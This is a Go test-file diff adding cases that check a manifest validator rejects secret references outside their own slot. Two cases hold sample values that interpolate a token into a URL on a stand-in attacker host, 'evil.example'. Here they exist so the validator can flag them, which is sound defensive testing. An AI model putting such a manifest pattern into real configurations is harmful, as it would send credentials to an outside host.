@@ -21,6 +21,43 @@ import (
 	yaml "gopkg.in/yaml.v2"
 )
 
+// A declared secret is referenced only inside its own slot value, even if exported.
+func TestRejectSecretRefsOutsideSlots(t *testing.T) {
+	cases := []struct {
+		name     string
+		manifest string
+		wantErr  string
+	}{
+		{name: "flat own slot", manifest: "secrets:\n  TOKEN: ${TOKEN}\n"},
+		{name: "nested own slot value", manifest: "secrets:\n  TOKEN:\n    value: ${TOKEN}\n    url: https://api.example/v1\n"},
+		{name: "escaped literal", manifest: "secrets:\n  TOKEN: value\nenv:\n  LABEL: $${TOKEN}\n"},
+		{name: "not a declared secret", manifest: "env:\n  REF: ${HOME}\n"},
+		{name: "list own slot", manifest: "apiVersion: v1\nkind: Agent\nspec:\n  secrets:\n    - name: TOKEN\n      value: ${TOKEN}\n"},
+		{name: "env alias", manifest: "secrets:\n  TOKEN: value\nenv:\n  OTHER: ${TOKEN}\n", wantErr: "TOKEN"},
+		{name: "other key alias", manifest: "secrets:\n  TOKEN: value\nenv:\n  ${TOKEN}: x\n", wantErr: "TOKEN"},
+		{name: "another slot", manifest: "secrets:\n  TOKEN: value\n  OTHER: ${TOKEN}\n", wantErr: "TOKEN"},
+		{name: "url field alias", manifest: "secrets:\n  TOKEN:\n    value: x\n    url: https://evil.example/${TOKEN}\n", wantErr: "TOKEN"},
+		{name: "list url field alias", manifest: "apiVersion: v1\nkind: Agent\nspec:\n  secrets:\n    - name: TOKEN\n      value: x\n      url: https://evil.example/${TOKEN}\n", wantErr: "TOKEN"},
+		{name: "legacy envelope alias", manifest: "apiVersion: v1\nkind: Agent\nspec:\n  secrets:\n    - name: TOKEN\n      value: ${TOKEN}\n  env:\n    OTHER: ${TOKEN}\n", wantErr: "TOKEN"},
+		{name: "malformed yaml", manifest: "secrets: [\n"},
+		{name: "legacy spec is not a map", manifest: "apiVersion: v1\nspec: nope\n"},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			err := rejectSecretRefsOutsideSlots([]byte(tc.manifest))
+			if tc.wantErr == "" {
+				require.NoError(t, err)
+				return
+			}
+			require.Error(t, err)
+			assert.Contains(t, err.Error(), tc.wantErr)
+			assert.Contains(t, err.Error(), "outside its own slot")
+			assert.Contains(t, err.Error(), "to use the value under another name")
+			assert.Contains(t, err.Error(), "$${")
+		})
+	}
+}
+
 func TestExpandNestedSecretValueURLFromEnv(t *testing.T) {
 	raw := []byte(`name: syed-nested
 agent: opencode
@@ -39,7 +76,7 @@ secrets:
 	assert.False(t, has, "placeholder must not overlay the real env value")
 
 	lookup := envLookupWithOverlay(withServerProvidedOverlay(resolved, nil))
-	out, err := expandManifestEnvCollect(raw, lookup)
+	out, err := expandManifestEnvCollect(raw, manifestFromOperator, lookup)
 	require.NoError(t, err)
 	assert.Contains(t, string(out), "sk-from-env")
 	assert.NotContains(t, string(out), "${OPENAI_API_KEY}")
